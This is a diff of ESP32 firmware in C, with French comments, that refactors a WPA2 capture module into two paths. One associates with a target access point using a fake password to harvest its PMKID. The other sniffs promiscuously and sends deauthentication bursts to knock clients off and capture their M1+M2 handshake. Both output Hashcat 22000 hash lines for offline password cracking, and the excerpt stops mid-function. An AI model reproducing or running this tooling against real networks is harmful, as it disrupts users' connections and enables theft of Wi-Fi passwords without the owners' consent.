@@ -14,15 +14,14 @@
 #include "eapol.h"
 #include "radio.h"
 
-// F15 : capture WPA2 unifiée. Une seule fenêtre d'écoute promiscuous sur le canal de l'AP cible
-// alimente les deux extracteurs du format Hashcat 22000 :
-//   - le PMKID lu dans l'EAPOL M1 (type 01). C'est le « fishing » d'hcxdumptool : l'ESP32
-//     s'associe lui-même avec un mot de passe factice et l'AP renvoie le PMKID avant toute
-//     vérification du mot de passe, sans couper de client ;
-//   - la paire M1+M2 d'un vrai client (type 02), obtenue en réveillant les clients par des
-//     rafales de deauth, quand l'AP n'annonce pas de PMKID.
-// La fenêtre commence par le PMKID seul, puis enchaîne automatiquement sur le handshake dans la
-// même session : le premier hash valide gagne.
+// F15 : capture WPA2, deux chemins strictement indépendants qui ne partagent que des
+// extracteurs statiques du format Hashcat 22000 :
+//   - PMKID (eapol_pmkid_capture) : l'ESP32 s'associe lui-même à l'AP ciblé avec un mot de passe
+//     factice et lit le PMKID (KDE constructeur OUI 00:0F:AC type 4) dans l'EAPOL M1, sans
+//     couper de client et sans aucune émission de deauth ;
+//   - Handshake (eapol_handshake_capture) : écoute promiscuous du canal de l'AP, rafales de
+//     deauth pour réveiller les clients déjà associés, puis paire M1+M2 d'un vrai client.
+// Aucun des deux chemins n'appelle l'autre ni n'enchaîne automatiquement sur l'autre.
 
 static const char *TAG = "eapol";
 
@@ -90,29 +89,32 @@ typedef struct {
     uint8_t replay[EAPOL_KEY_REPLAY_LEN];
 } m1_slot_t;
 
+/* État du chemin PMKID : écrit par le callback promiscuous (tâche Wi-Fi), lu par le travail
+ * après la fermeture de la fenêtre d'écoute. */
 typedef struct {
     uint8_t target[6];                          // BSSID écouté
-    volatile bool pmkid_found;
+    volatile bool found;
     uint8_t pmkid[PMKID_LEN];
-    uint8_t pmkid_sta[6];
+    uint8_t sta[6];                             // client du M1 (notre MAC aléatoire)
+} pmkid_state_t;
+
+/* État du chemin handshake, mêmes règles de concurrence que le PMKID. */
+typedef struct {
+    uint8_t target[6];                          // BSSID écouté
     m1_slot_t m1[EAPOL_M1_SLOTS];
     uint8_t m1_next;                            // prochain emplacement écrasé
-    volatile bool hs_found;
-    uint8_t hs_sta[6];
-    uint8_t hs_anonce[EAPOL_KEY_NONCE_LEN];
-    uint8_t hs_mic[EAPOL_KEY_MIC_LEN];
-    uint8_t hs_eapol[HANDSHAKE_EAPOL_MAX];
-    uint16_t hs_eapol_len;
-} capture_state_t;
+    volatile bool found;
+    uint8_t sta[6];
+    uint8_t anonce[EAPOL_KEY_NONCE_LEN];
+    uint8_t mic[EAPOL_KEY_MIC_LEN];
+    uint8_t eapol[HANDSHAKE_EAPOL_MAX];
+    uint16_t eapol_len;
+} handshake_state_t;
 
-/* Écrit par le callback promiscuous (tâche Wi-Fi), lu par le travail après la fermeture de la
- * fenêtre d'écoute. */
+/* Fenêtre d'écoute ouverte : les callbacks promiscuous n'écrivent l'état que dans ce cas. */
 static volatile bool s_listen;
-static volatile bool s_accept_pmkid;
-static volatile bool s_accept_hs;
-static uint8_t s_own_mac[6];            // MAC de notre STA : son M1 donne un PMKID valide (calculé
-                                        // par l'AP), mais son M2 est signé avec le faux mot de passe
-static capture_state_t s_state;
+static pmkid_state_t s_pmkid;
+static handshake_state_t s_hs;
 
 /* Extrait la trame EAPOL-Key d'une trame data échangée avec le BSSID ciblé. */
 static bool IRAM_ATTR extract_eapol(const wifi_promiscuous_pkt_t *pkt, const uint8_t target[6],
@@ -196,9 +198,9 @@ static bool IRAM_ATTR pmkid_scan(const uint8_t *key, uint16_t key_len, const uin
         if (!nonzero) {
             return false;
         }
-        memcpy(s_state.pmkid, pmkid, PMKID_LEN);
-        memcpy(s_state.pmkid_sta, sta, 6);
-        s_state.pmkid_found = true;
+        memcpy(s_pmkid.pmkid, pmkid, PMKID_LEN);
+        memcpy(s_pmkid.sta, sta, 6);
+        s_pmkid.found = true;
         return true;
     }
     return false;
@@ -209,22 +211,22 @@ static void IRAM_ATTR m1_store(const uint8_t *key, const uint8_t *sta)
 {
     m1_slot_t *slot = NULL;
     for (int i = 0; i < EAPOL_M1_SLOTS; i++) {
-        if (s_state.m1[i].valid && memcmp(s_state.m1[i].sta, sta, 6) == 0) {
-            slot = &s_state.m1[i];
+        if (s_hs.m1[i].valid && memcmp(s_hs.m1[i].sta, sta, 6) == 0) {
+            slot = &s_hs.m1[i];
             break;
         }
     }
     if (slot == NULL) {
         for (int i = 0; i < EAPOL_M1_SLOTS; i++) {
-            if (!s_state.m1[i].valid) {
-                slot = &s_state.m1[i];
+            if (!s_hs.m1[i].valid) {
+                slot = &s_hs.m1[i];
                 break;
             }
         }
     }
     if (slot == NULL) {
-        slot = &s_state.m1[s_state.m1_next];
-        s_state.m1_next = (uint8_t)((s_state.m1_next + 1) % EAPOL_M1_SLOTS);
+        slot = &s_hs.m1[s_hs.m1_next];
+        s_hs.m1_next = (uint8_t)((s_hs.m1_next + 1) % EAPOL_M1_SLOTS);
     }
     memcpy(slot->sta, sta, 6);
     memcpy(slot->replay, key + EAPOL_KEY_REPLAY_OFF, EAPOL_KEY_REPLAY_LEN);
@@ -241,33 +243,29 @@ static void IRAM_ATTR m2_match(const uint8_t *eapol, uint16_t eapol_len, const u
         return;
     }
     for (int i = 0; i < EAPOL_M1_SLOTS; i++) {
-        const m1_slot_t *slot = &s_state.m1[i];
+        const m1_slot_t *slot = &s_hs.m1[i];
         if (!slot->valid || memcmp(slot->sta, sta, 6) != 0) {
             continue;
         }
         if (memcmp(key + EAPOL_KEY_REPLAY_OFF, slot->replay, EAPOL_KEY_REPLAY_LEN) != 0) {
             continue;
         }
-        memcpy(s_state.hs_sta, sta, 6);
-        memcpy(s_state.hs_anonce, slot->anonce, EAPOL_KEY_NONCE_LEN);
-        memcpy(s_state.hs_mic, key + EAPOL_KEY_MIC_OFF, EAPOL_KEY_MIC_LEN);
-        memcpy(s_state.hs_eapol, eapol, eapol_len);
-        memset(s_state.hs_eapol + EAPOL_HDR_LEN + EAPOL_KEY_MIC_OFF, 0, EAPOL_KEY_MIC_LEN);
-        s_state.hs_eapol_len = eapol_len;
-        s_state.hs_found = true;
+        memcpy(s_hs.sta, sta, 6);
+        memcpy(s_hs.anonce, slot->anonce, EAPOL_KEY_NONCE_LEN);
+        memcpy(s_hs.mic, key + EAPOL_KEY_MIC_OFF, EAPOL_KEY_MIC_LEN);
+        memcpy(s_hs.eapol, eapol, eapol_len);
+        memset(s_hs.eapol + EAPOL_HDR_LEN + EAPOL_KEY_MIC_OFF, 0, EAPOL_KEY_MIC_LEN);
+        s_hs.eapol_len = eapol_len;
+        s_hs.found = true;
         return;
     }
 }
 
-/* Callback promiscuous (tâche Wi-Fi) : M1 -> PMKID + mémorisation de l'ANonce ; M2 -> paire. */
-static void IRAM_ATTR capture_rx_cb(void *buf, wifi_promiscuous_pkt_type_t type)
+/* Callback promiscuous du chemin PMKID (tâche Wi-Fi) : seul le KDE PMKID d'un M1 est retenu,
+ * aucun M1 n'est mémorisé et aucun M2 n'est examiné. */
+static void IRAM_ATTR pmkid_rx_cb(void *buf, wifi_promiscuous_pkt_type_t type)
 {
-    if (!s_listen) {
-        return;
-    }
-    const bool pmkid_done = !s_accept_pmkid || s_state.pmkid_found;
-    const bool hs_done = !s_accept_hs || s_state.hs_found;
-    if (pmkid_done && hs_done) {
+    if (!s_listen || s_pmkid.found) {
         return;
     }
     if (type != WIFI_PKT_DATA) {
@@ -276,7 +274,7 @@ static void IRAM_ATTR capture_rx_cb(void *buf, wifi_promiscuous_pkt_type_t type)
     const uint8_t *eapol;
     uint16_t eapol_len;
     const uint8_t *sta;
-    if (!extract_eapol((const wifi_promiscuous_pkt_t *)buf, s_state.target, &eapol, &eapol_len,
+    if (!extract_eapol((const wifi_promiscuous_pkt_t *)buf, s_pmkid.target, &eapol, &eapol_len,
                        &sta)) {
         return;
     }
@@ -293,19 +291,46 @@ static void IRAM_ATTR capture_rx_cb(void *buf, wifi_promiscuous_pkt_type_t type)
     const bool ack = (info & KEY_INFO_ACK) != 0;
     const bool mic = (info & KEY_INFO_MIC) != 0;
     const bool install = (info & KEY_INFO_INSTALL) != 0;
-    const bool own = memcmp(sta, s_own_mac, 6) == 0;
     if (ack && !mic && !install) {                                     // M1 (AP -> STA)
-        if (!pmkid_done) {
-            (void)pmkid_scan(key, key_len, sta);
-        }
-        // Notre propre association factice produit aussi un M1, mais son M2 serait signé avec le
-        // faux mot de passe : il ne doit jamais devenir un hash de handshake.
-        if (!hs_done && !own) {
-            m1_store(key, sta);
-        }
+        (void)pmkid_scan(key, key_len, sta);
+    }
+}
+
+/* Callback promiscuous du chemin handshake (tâche Wi-Fi) : M1 -> mémorisation de l'ANonce,
+ * M2 -> paire. Aucun PMKID n'est lu et aucune association n'est en cours. */
+static void IRAM_ATTR handshake_rx_cb(void *buf, wifi_promiscuous_pkt_type_t type)
+{
+    if (!s_listen || s_hs.found) {
         return;
     }
-    if (!ack && mic && !install && !hs_done && !own) {                 // M2 (STA -> AP)
+    if (type != WIFI_PKT_DATA) {
+        return;
+    }
+    const uint8_t *eapol;
+    uint16_t eapol_len;
+    const uint8_t *sta;
+    if (!extract_eapol((const wifi_promiscuous_pkt_t *)buf, s_hs.target, &eapol, &eapol_len,
+                       &sta)) {
+        return;
+    }
+    const uint8_t *key = eapol + EAPOL_HDR_LEN;
+    const uint16_t key_len = (uint16_t)(eapol_len - EAPOL_HDR_LEN);
+    if (key_len < EAPOL_KEY_MIN_LEN || key[0] != EAPOL_KEY_DESC_RSN) {
+        return;
+    }
+    const uint16_t info = (uint16_t)(((uint16_t)key[EAPOL_KEY_INFO_OFF] << 8) |
+                                     key[EAPOL_KEY_INFO_OFF + 1]);
+    if ((info & KEY_INFO_PAIRWISE) == 0) {
+        return;
+    }
+    const bool ack = (info & KEY_INFO_ACK) != 0;
+    const bool mic = (info & KEY_INFO_MIC) != 0;
+    const bool install = (info & KEY_INFO_INSTALL) != 0;
+    if (ack && !mic && !install) {                                     // M1 (AP -> STA)
+        m1_store(key, sta);
+        return;
+    }
+    if (!ack && mic && !install) {                                     // M2 (STA -> AP)
         m2_match(eapol, eapol_len, key, sta);
     }
 }
@@ -356,15 +381,15 @@ static void format_pmkid(eapol_capture_t *out, const char *ssid)
     hc_line_t l = { out->hash, sizeof out->hash, 0 };
     out->hash[0] = '\0';
     hc_str(&l, "WPA*01*");
-    hc_hex(&l, s_state.pmkid, PMKID_LEN);
+    hc_hex(&l, s_pmkid.pmkid, PMKID_LEN);
     hc_str(&l, "*");
     hc_hex(&l, out->bssid, 6);
     hc_str(&l, "*");
-    hc_hex(&l, s_state.pmkid_sta, 6);
+    hc_hex(&l, s_pmkid.sta, 6);
     hc_str(&l, "*");
     hc_hex(&l, (const uint8_t *)ssid, strlen(ssid));
     hc_str(&l, "***01");
-    memcpy(out->sta, s_state.pmkid_sta, 6);
+    memcpy(out->sta, s_pmkid.sta, 6);
     out->type = EAPOL_CAP_PMKID;
 }
 
@@ -375,19 +400,19 @@ static void format_handshake(eapol_capture_t *out, const char *ssid)
     hc_line_t l = { out->hash, sizeof out->hash, 0 };
     out->hash[0] = '\0';
     hc_str(&l, "WPA*02*");
-    hc_hex(&l, s_state.hs_mic, EAPOL_KEY_MIC_LEN);
+    hc_hex(&l, s_hs.mic, EAPOL_KEY_MIC_LEN);
     hc_str(&l, "*");
     hc_hex(&l, out->bssid, 6);
     hc_str(&l, "*");
-    hc_hex(&l, s_state.hs_sta, 6);
+    hc_hex(&l, s_hs.sta, 6);
     hc_str(&l, "*");
     hc_hex(&l, (const uint8_t *)ssid, strlen(ssid));
     hc_str(&l, "*");
-    hc_hex(&l, s_state.hs_anonce, EAPOL_KEY_NONCE_LEN);
+    hc_hex(&l, s_hs.anonce, EAPOL_KEY_NONCE_LEN);
     hc_str(&l, "*");
-    hc_hex(&l, s_state.hs_eapol, s_state.hs_eapol_len);
+    hc_hex(&l, s_hs.eapol, s_hs.eapol_len);
     hc_str(&l, "*00");
-    memcpy(out->sta, s_state.hs_sta, 6);
+    memcpy(out->sta, s_hs.sta, 6);
     out->type = EAPOL_CAP_HANDSHAKE;
 }
 
@@ -421,7 +446,7 @@ static bool sta_connect(void)
         if (err == ESP_OK) {
             return true;
         }
-        ESP_LOGW(TAG, "capture : association refusée (%s), nouvel essai", esp_err_to_name(err));
+        ESP_LOGW(TAG, "pmkid : association refusée (%s), nouvel essai", esp_err_to_name(err));
         vTaskDelay(pdMS_TO_TICKS(EAPOL_CHANNEL_RETRY_MS));
         radio_wdt_reset();
     }
@@ -431,7 +456,7 @@ static bool sta_connect(void)
 static bool m1_seen(void)
 {
     for (int i = 0; i < EAPOL_M1_SLOTS; i++) {
-        if (s_state.m1[i].valid) {
+        if (s_hs.m1[i].valid) {
             return true;
         }
     }
@@ -459,7 +484,7 @@ static void deauth_burst(const uint8_t bssid[6], uint16_t *seq)
         const esp_err_t err = esp_wifi_80211_tx(WIFI_IF_STA, frame, (int)sizeof frame, false);
         if (err != ESP_OK && !warned) {
             warned = true;                             // une seule ligne par rafale
-            ESP_LOGW(TAG, "capture : deauth non transmis (%s)", esp_err_to_name(err));
+            ESP_LOGW(TAG, "handshake : deauth non transmis (%s)", esp_err_to_name(err));
         }
         if (i + 1 < HANDSHAKE_DEAUTH_BURST) {
             vTaskDelay(pdMS_TO_TICKS(HANDSHAKE_DEAUTH_MS));
@@ -467,18 +492,46 @@ static void deauth_burst(const uint8_t bssid[6], uint16_t *seq)
     }
 }
 
-typedef struct {
-    uint8_t bssid[6];
-    const char *ssid;
-    uint8_t channel;
-    uint32_t timeout_s;
-    bool want_pmkid;
-    bool want_handshake;
-    uint32_t pmkid_window_s;       // fenêtre PMKID avant le repli handshake
-} capture_cfg_t;
+/* Les puces Wi-Fi 6 (ESP32-C5) livrent les trames data agrégées sous leurs propres masques :
+ * les inclure évite de rater un EAPOL encapsulé en MPDU/AMPDU. */
+static esp_err_t promiscuous_open(wifi_promiscuous_cb_t cb)
+{
+    const wifi_promiscuous_filter_t filt = {
+        .filter_mask = WIFI_PROMIS_FILTER_MASK_DATA | WIFI_PROMIS_FILTER_MASK_DATA_MPDU |
+                       WIFI_PROMIS_FILTER_MASK_DATA_AMPDU,
+    };
+    esp_err_t err = esp_wifi_set_promiscuous_filter(&filt);
+    if (err == ESP_OK) {
+        err = esp_wifi_set_promiscuous_rx_cb(cb);
+    }
+    if (err == ESP_OK) {
+        err = esp_wifi_set_promiscuous(true);
+    }
+    if (err != ESP_OK) {
+        esp_wifi_set_promiscuous_rx_cb(NULL);
+        esp_wifi_set_promiscuous(false);
+    }
+    return err;
+}
 
-static esp_err_t capture_validate(const uint8_t bssid[6], const char *ssid, uint8_t channel,
-                                  eapol_capture_t *out)
+/* Rend la radio dans l'état attendu par l'arbitre : MAC d'origine restaurée et 4G remise en
+ * route par défaut (F15-T5). */
+static void radio_restore(const uint8_t orig_mac[6], bool mac_set)
+{
+    if (mac_set) {
+        const esp_err_t err = esp_wifi_set_mac(WIFI_IF_STA, orig_mac);
+        if (err != ESP_OK) {
+            ESP_LOGE(TAG, "restauration de la MAC impossible (%s)", esp_err_to_name(err));
+        }
+    }
+    esp_netif_t *ppp = esp_netif_get_handle_from_ifkey("PPP_DEF");   // clé de ESP_NETIF_DEFAULT_PPP()
+    if (ppp != NULL) {
+        esp_netif_set_default_netif(ppp);              // la 4G redevient la route par défaut (F15-T5)
+    }
+}
+
+static esp_err_t validate_args(const uint8_t bssid[6], const char *ssid, uint8_t channel,
+                               eapol_capture_t *out)
 {
     if (bssid == NULL || ssid == NULL || ssid[0] == '\0' || strlen(ssid) > 32 || out == NULL) {
         return ESP_ERR_INVALID_ARG;
@@ -490,157 +543,97 @@ static esp_err_t capture_validate(const uint8_t bssid[6], const char *ssid, uint
     return ESP_OK;
 }
 
-static esp_err_t capture_run(const capture_cfg_t *cfg, eapol_capture_t *out)
+/* MAC aléatoire pour la fenêtre d'écoute, non bloquante : la STA publiée dans le hash est de
+ * toute façon relue dans la trame capturée, jamais supposée. Renvoie ESP_OK et `mac_set` faux
+ * si le pilote refuse le changement. */
+static esp_err_t mac_randomize(bool *mac_set, uint8_t orig_mac[6])
 {
-    bool want_pmkid = cfg->want_pmkid;
-    const bool want_hs = cfg->want_handshake;
-    bool mac_set = false;
-    bool configured = false;
-    bool promisc = false;
-    bool armed = false;            // fenêtre d'écoute ouverte : s_state est à jour
-    wifi_config_t w = { 0 };
-    uint8_t orig_mac[6];
-
-    memcpy(out->bssid, cfg->bssid, 6);
-
     esp_err_t err = esp_wifi_get_mac(WIFI_IF_STA, orig_mac);
     if (err != ESP_OK) {
-        ESP_LOGE(TAG, "capture : MAC d'origine illisible (%s)", esp_err_to_name(err));
+        ESP_LOGE(TAG, "MAC d'origine illisible (%s)", esp_err_to_name(err));
         return err;
     }
-
+    *mac_set = false;
     uint8_t rnd_mac[6];
     randomize_mac(rnd_mac);
     err = esp_wifi_set_mac(WIFI_IF_STA, rnd_mac);
     if (err == ESP_OK) {
-        mac_set = true;
+        *mac_set = true;
     } else {
-        // Non bloquant : l'association reste possible, et la STA publiée dans le hash est de
-        // toute façon relue dans la trame capturée, jamais supposée.
-        ESP_LOGW(TAG, "capture : MAC aléatoire refusée (%s), MAC permanente conservée",
-                 esp_err_to_name(err));
+        ESP_LOGW(TAG, "MAC aléatoire refusée (%s), MAC permanente conservée", esp_err_to_name(err));
+    }
+    return ESP_OK;
+}
+
+esp_err_t eapol_pmkid_capture(const uint8_t bssid[6], const char *ssid, uint8_t channel,
+                              uint32_t timeout_s, eapol_capture_t *out)
+{
+    esp_err_t err = validate_args(bssid, ssid, channel, out);
+    if (err != ESP_OK) {
+        return err;
+    }
+    if (timeout_s == 0) {
+        timeout_s = PMKID_TIMEOUT_S;
+    }
+    if (timeout_s > PMKID_TIMEOUT_MAX_S) {
+        timeout_s = PMKID_TIMEOUT_MAX_S;
+    }
+    memcpy(out->bssid, bssid, 6);
+    memset(&s_pmkid, 0, sizeof s_pmkid);             // aucun état d'un travail précédent
+    memcpy(s_pmkid.target, bssid, 6);
+
+    uint8_t orig_mac[6];
+    bool mac_set = false;
+    bool configured = false;
+    bool promisc = false;
+    wifi_config_t w = { 0 };
+
+    err = mac_randomize(&mac_set, orig_mac);
+    if (err != ESP_OK) {
+        return err;
     }
 
-    err = channel_set(cfg->channel);
+    err = channel_set(channel);
     if (err != ESP_OK) {
-        if (!want_pmkid) {
-            // Sans association pour recadrer la radio, une capture handshake sur le mauvais canal
-            // est un échec silencieux : on abandonne.
-            ESP_LOGE(TAG, "capture : canal %u indisponible (%s)", (unsigned)cfg->channel,
-                     esp_err_to_name(err));
-            goto cleanup;
-        }
         // L'association qui suit recadre la radio sur le canal de l'AP : ne pas tout perdre pour
         // un refus transitoire du pilote (bascule de bande juste après une session de scan).
-        ESP_LOGW(TAG, "capture : canal %u non confirmé (%s), l'association recadre",
-                 (unsigned)cfg->channel, esp_err_to_name(err));
+        ESP_LOGW(TAG, "pmkid : canal %u non confirmé (%s), l'association recadre",
+                 (unsigned)channel, esp_err_to_name(err));
         err = ESP_OK;
     }
 
-    if (want_pmkid) {
-        strlcpy((char *)w.sta.ssid, cfg->ssid, sizeof w.sta.ssid);
-        strlcpy((char *)w.sta.password, PMKID_FAKE_PASS, sizeof w.sta.password);
-        w.sta.bssid_set = true;
-        memcpy(w.sta.bssid, cfg->bssid, 6);
-        w.sta.channel = cfg->channel;
-        w.sta.threshold.authmode = WIFI_AUTH_OPEN;      // l'AP décide du mode réel
-        err = esp_wifi_set_config(WIFI_IF_STA, &w);
-        if (err == ESP_OK) {
-            configured = true;
-        } else {
-            ESP_LOGW(TAG, "capture : configuration STA refusée (%s)%s", esp_err_to_name(err),
-                     want_hs ? ", repli handshake seul" : "");
-            want_pmkid = false;
-            if (!want_hs) {
-                goto cleanup;
-            }
-        }
-    }
-
-    memset(&s_state, 0, sizeof s_state);
-    memcpy(s_state.target, cfg->bssid, 6);
-    memcpy(s_own_mac, mac_set ? rnd_mac : orig_mac, 6);
-    s_accept_pmkid = want_pmkid;
-    s_accept_hs = want_hs;
-
-    // Les puces Wi-Fi 6 (ESP32-C5) livrent les trames data agrégées sous leurs propres masques :
-    // les inclure évite de rater un EAPOL encapsulé en MPDU/AMPDU.
-    const wifi_promiscuous_filter_t filt = {
-        .filter_mask = WIFI_PROMIS_FILTER_MASK_DATA | WIFI_PROMIS_FILTER_MASK_DATA_MPDU |
-                       WIFI_PROMIS_FILTER_MASK_DATA_AMPDU,
-    };
-    err = esp_wifi_set_promiscuous_filter(&filt);
-    if (err == ESP_OK) {
-        err = esp_wifi_set_promiscuous_rx_cb(capture_rx_cb);
-    }
-    if (err == ESP_OK) {
-        err = esp_wifi_set_promiscuous(true);
-    }
+    strlcpy((char *)w.sta.ssid, ssid, sizeof w.sta.ssid);
+    strlcpy((char *)w.sta.password, PMKID_FAKE_PASS, sizeof w.sta.password);
+    w.sta.bssid_set = true;
+    memcpy(w.sta.bssid, bssid, 6);
+    w.sta.channel = channel;
+    w.sta.threshold.authmode = WIFI_AUTH_OPEN;      // l'AP décide du mode réel
+    err = esp_wifi_set_config(WIFI_IF_STA, &w);
     if (err != ESP_OK) {
-        ESP_LOGE(TAG, "capture : mode promiscuous refusé (%s)", esp_err_to_name(err));
-        esp_wifi_set_promiscuous_rx_cb(NULL);
-        esp_wifi_set_promiscuous(false);
+        ESP_LOGE(TAG, "pmkid : configuration STA refusée (%s)", esp_err_to_name(err));
+        goto cleanup;
+    }
+    configured = true;
+
+    err = promiscuous_open(pmkid_rx_cb);
+    if (err != ESP_OK) {
+        ESP_LOGE(TAG, "pmkid : mode promiscuous refusé (%s)", esp_err_to_name(err));
         goto cleanup;
     }
     promisc = true;
-    armed = true;
     s_listen = true;
 
-    if (configured && !sta_connect()) {
-        ESP_LOGW(TAG, "capture : association impossible, PMKID improbable (handshake conservé)");
+    if (!sta_connect()) {
+        ESP_LOGW(TAG, "pmkid : association impossible, PMKID improbable");
     }
 
-    ESP_LOGW(TAG, "capture : %02x:%02x:%02x:%02x:%02x:%02x « %s » canal %u, %u s%s%s",
-             (unsigned)cfg->bssid[0], (unsigned)cfg->bssid[1], (unsigned)cfg->bssid[2],
-             (unsigned)cfg->bssid[3], (unsigned)cfg->bssid[4], (unsigned)cfg->bssid[5],
-             cfg->ssid, (unsigned)cfg->channel, (unsigned)cfg->timeout_s,
-             want_pmkid ? ", PMKID d'abord" : "", want_hs ? " + handshake" : "");
+    ESP_LOGW(TAG, "pmkid : %02x:%02x:%02x:%02x:%02x:%02x « %s » canal %u, %u s",
+             (unsigned)bssid[0], (unsigned)bssid[1], (unsigned)bssid[2], (unsigned)bssid[3],
+             (unsigned)bssid[4], (unsigned)bssid[5], ssid, (unsigned)channel,
+             (unsigned)timeout_s);
 
-    uint32_t pmkid_s = want_pmkid ? cfg->pmkid_window_s : 0;
-    if (pmkid_s > cfg->timeout_s) {
-        pmkid_s = cfg->timeout_s;
-    }
-    const int64_t start = esp_timer_get_time();
-    const int64_t hs_at = start + (int64_t)pmkid_s * 1000000;
-    const int64_t end = start + (int64_t)cfg->timeout_s * 1000000;
-    int64_t last_burst = 0;
-    uint16_t seq = 0;
-    bool fallback_logged = false;
-
-    while (!radio_should_stop()) {
-        if (want_pmkid && s_state.pmkid_found) {
-            break;
-        }
-        if (want_hs && s_state.hs_found) {
-            break;
-        }
-        const int64_t now = esp_timer_get_time();
-        if (now >= end) {
-            break;
-        }
-        if (want_hs && now >= hs_at) {
-            if (configured) {
-                // Libérer l'association factice avant les rafales : l'émission de trames brutes
-                // et l'écoute des vrais clients redeviennent prioritaires.
-                esp_wifi_disconnect();
-                memset(&w, 0, sizeof w);               // pas de reconnexion automatique
-                esp_wifi_set_config(WIFI_IF_STA, &w);
-                configured = false;
-                vTaskDelay(pdMS_TO_TICKS(EAPOL_CHANNEL_RETRY_MS));
-                radio_wdt_reset();
-            }
-            if (!fallback_logged) {
-                fallback_logged = true;
-                ESP_LOGW(TAG, "capture : aucun PMKID reçu, repli handshake M1+M2");
-            }
-            // Une fois un M1 vu, plus de rafale : un nouveau deauth ferait repartir le client de
-            // zéro au lieu de laisser arriver son M2.
-            if (!m1_seen() &&
-                (last_burst == 0 || (now - last_burst) >= (int64_t)HANDSHAKE_REBURST_MS * 1000)) {
-                deauth_burst(cfg->bssid, &seq);
-                last_burst = esp_timer_get_time();
-            }
-        }
+    const int64_t end = esp_timer_get_time() + (int64_t)timeout_s * 1000000;
+    while (!radio_should_stop() && !s_pmkid.found && esp_timer_get_time() < end) {
         vTaskDelay(pdMS_TO_TICKS(HANDSHAKE_POLL_MS));
         radio_wdt_reset();
     }
@@ -657,63 +650,24 @@ cleanup:
         memset(&w, 0, sizeof w);                       // pas de reconnexion automatique après le travail
         esp_wifi_set_config(WIFI_IF_STA, &w);
     }
-    if (mac_set) {
-        const esp_err_t restore = esp_wifi_set_mac(WIFI_IF_STA, orig_mac);
-        if (restore != ESP_OK) {
-            ESP_LOGE(TAG, "capture : restauration de la MAC impossible (%s)",
-                     esp_err_to_name(restore));
-        }
-    }
-    esp_netif_t *ppp = esp_netif_get_handle_from_ifkey("PPP_DEF");   // clé de ESP_NETIF_DEFAULT_PPP()
-    if (ppp != NULL) {
-        esp_netif_set_default_netif(ppp);              // la 4G redevient la route par défaut (F15-T5)
-    }
+    radio_restore(orig_mac, mac_set);
 
-    if (armed && want_pmkid && s_state.pmkid_found) {
-        format_pmkid(out, cfg->ssid);
-        ESP_LOGW(TAG, "capture : PMKID de « %s » (WPA*01*)", cfg->ssid);
-        return ESP_OK;
-    }
-    if (armed && want_hs && s_state.hs_found) {
-        format_handshake(out, cfg->ssid);
-        ESP_LOGW(TAG, "capture : paire M1+M2 de « %s » (WPA*02*, %u o EAPOL)", cfg->ssid,
-                 (unsigned)s_state.hs_eapol_len);
+    if (s_pmkid.found) {
+        format_pmkid(out, ssid);
+        ESP_LOGW(TAG, "pmkid : PMKID de « %s » (WPA*01*)", ssid);
         return ESP_OK;
     }
     if (err != ESP_OK) {
         return err;
     }
-    ESP_LOGW(TAG, "capture : aucun hash PMKID ni handshake pour « %s » en %u s", cfg->ssid,
-             (unsigned)cfg->timeout_s);
+    ESP_LOGW(TAG, "pmkid : aucun PMKID pour « %s » en %u s", ssid, (unsigned)timeout_s);
     return ESP_ERR_NOT_FOUND;
-}
-
-esp_err_t eapol_pmkid_capture(const uint8_t bssid[6], const char *ssid, uint8_t channel,
-                              uint32_t timeout_s, eapol_capture_t *out)
-{
-    esp_err_t err = capture_validate(bssid, ssid, channel, out);
-    if (err != ESP_OK) {
-        return err;
-    }
-    if (timeout_s == 0) {
-        timeout_s = PMKID_TIMEOUT_S;
-    }
-    if (timeout_s > PMKID_TIMEOUT_MAX_S) {
-        timeout_s = PMKID_TIMEOUT_MAX_S;
-    }
-    capture_cfg_t cfg = { 0 };
-    memcpy(cfg.bssid, bssid, 6);
-    cfg.ssid = ssid;
-    cfg.channel = channel;
-    cfg.timeout_s = timeout_s;
-    cfg.want_pmkid = true;
-    return capture_run(&cfg, out);
 }
 
 esp_err_t eapol_handshake_capture(const uint8_t bssid[6], const char *ssid, uint8_t channel,
                                   uint32_t timeout_s, eapol_capture_t *out)
 {
-    esp_err_t err = capture_validate(bssid, ssid, channel, out);
+    esp_err_t err = validate_args(bssid, ssid, channel, out);
     if (err != ESP_OK) {
         return err;
     }
@@ -723,35 +677,76 @@ esp_err_t eapol_handshake_capture(const uint8_t bssid[6], const char *ssid, uint
     if (timeout_s > HANDSHAKE_MAX_S) {
         timeout_s = HANDSHAKE_MAX_S;
     }
-    capture_cfg_t cfg = { 0 };
-    memcpy(cfg.bssid, bssid, 6);
-    cfg.ssid = ssid;
-    cfg.channel = channel;
-    cfg.timeout_s = timeout_s;
-    cfg.want_handshake = true;
-    return capture_run(&cfg, out);
-}
+    memcpy(out->bssid, bssid, 6);
+    memset(&s_hs, 0, sizeof s_hs);                   // aucun état d'un travail précédent
+    memcpy(s_hs.target, bssid, 6);
 
-esp_err_t eapol_capture_wpa(const uint8_t bssid[6], const char *ssid, uint8_t channel,
-                            uint32_t timeout_s, eapol_capture_t *out)
-{
-    esp_err_t err = capture_validate(bssid, ssid, channel, out);
+    uint8_t orig_mac[6];
+    bool mac_set = false;
+    bool promisc = false;
+
+    err = mac_randomize(&mac_set, orig_mac);
     if (err != ESP_OK) {
         return err;
     }
-    if (timeout_s == 0) {
-        timeout_s = CAPTURE_TIMEOUT_S;
+
+    // Sans association pour recadrer la radio, une capture handshake sur le mauvais canal est un
+    // échec silencieux : on abandonne.
+    err = channel_set(channel);
+    if (err != ESP_OK) {
+        ESP_LOGE(TAG, "handshake : canal %u indisponible (%s)", (unsigned)channel,
+                 esp_err_to_name(err));
+        goto cleanup;
     }
-    if (timeout_s > CAPTURE_MAX_S) {
-        timeout_s = CAPTURE_MAX_S;
+
+    err = promiscuous_open(handshake_rx_cb);
+    if (err != ESP_OK) {
+        ESP_LOGE(TAG, "handshake : mode promiscuous refusé (%s)", esp_err_to_name(err));
+        goto cleanup;
     }
-    capture_cfg_t cfg = { 0 };
-    memcpy(cfg.bssid, bssid, 6);
-    cfg.ssid = ssid;
-    cfg.channel = channel;
-    cfg.timeout_s = timeout_s;
-    cfg.want_pmkid = true;
-    cfg.want_handshake = true;
-    cfg.pmkid_window_s = PMKID_PHASE_S;
-    return capture_run(&cfg, out);
+    promisc = true;
+    s_listen = true;
+
+    ESP_LOGW(TAG, "handshake : %02x:%02x:%02x:%02x:%02x:%02x « %s » canal %u, %u s",
+             (unsigned)bssid[0], (unsigned)bssid[1], (unsigned)bssid[2], (unsigned)bssid[3],
